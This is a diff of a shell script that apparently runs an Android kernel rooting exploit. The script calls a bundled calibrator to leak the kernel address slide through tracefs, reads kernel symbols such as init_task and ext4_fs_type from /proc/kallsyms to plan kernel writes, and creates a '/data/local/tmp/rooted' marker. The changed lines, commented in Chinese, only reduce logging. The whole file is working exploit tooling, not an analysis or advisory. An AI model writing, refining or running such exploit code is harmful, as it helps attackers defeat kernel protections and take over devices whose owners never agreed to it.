@@ -21,7 +21,9 @@ case "$BASE" in
     CAL="$RD/calib"; mkdir -p "$CAL"; rm -f "$CAL/slide.txt" "$RD/calib.log"
     /system/bin/env -i PATH=/system/bin:/vendor/bin HOME="$CAL" TMPDIR="$CAL" CVE98937_HOME="$CAL" ANDROID_ROOT=/system ANDROID_DATA=/data /system/bin/timeout 12 "$D/ek98937_calib_exec" "$D/ek98937_tracefs_core" calibrate-a --slide < /dev/null > "$RD/calib.log" 2>&1
     CRC=$?; L "tracefs calibrator rc=$CRC bytes=$(wc -c < "$RD/calib.log" 2>/dev/null)"
-    grep -E "^\[calib_a\]|C98937_(STATUS|SLIDE)" "$RD/calib.log" | while IFS= read -r ln; do L "$ln"; done
+    # 9.7xx: 只转发结论行（原来是 calibrate-a 的每一行进日志，几十行纯噪声）；
+    # Kotlin 侧只认 EK98937_RESULT=OK，这里逐行转发没有任何消费者。
+    grep -E "C98937_(STATUS|SLIDE)" "$RD/calib.log" 2>/dev/null | tail -n 2 | while IFS= read -r ln; do L "$ln"; done
     SL=""; [ -f "$CAL/slide.txt" ] && SL=$(tr -d " \r\n" < "$CAL/slide.txt" 2>/dev/null)
     case "$SL" in 0x*|0X*) ;; *) L "tracefs calibration produced no slide"; exit 22;; esac
     SL=$(printf "%s" "$SL" | tr "A-F" "a-f")
@@ -43,9 +45,9 @@ if [ -r /proc/kallsyms ]; then
 fi
 # An empty table is not fatal: the engine falls back to its compiled-in symbol table.
 if ! grep -q " 0x" "$SYMS" 2>/dev/null; then L "runtime kallsyms unavailable; using compiled-in symbol table"; fi
-L "gl3 syms=$(grep -c " 0x" "$SYMS")/233"
+# 9.7xx: 原来的 syms 计数只是日志，却每次多 fork 一个 grep -c；空表的告警上一行已经给了。
 SEQF="$RD/seq"; echo 0 > "$SEQF"
-MARK=/data/local/tmp/rooted; rm -f "$MARK" "$RD/done.log"
+MARK=/data/local/tmp/rooted; rm -f "$MARK"
 # Write plan. No manual calibration: the four GhostLock locks, ext4_fs_type and
 # init_task come from this boot's kallsyms. Addresses exceed mksh's 32-bit
 # arithmetic, so the 64-bit math below is done per hex digit in awk.
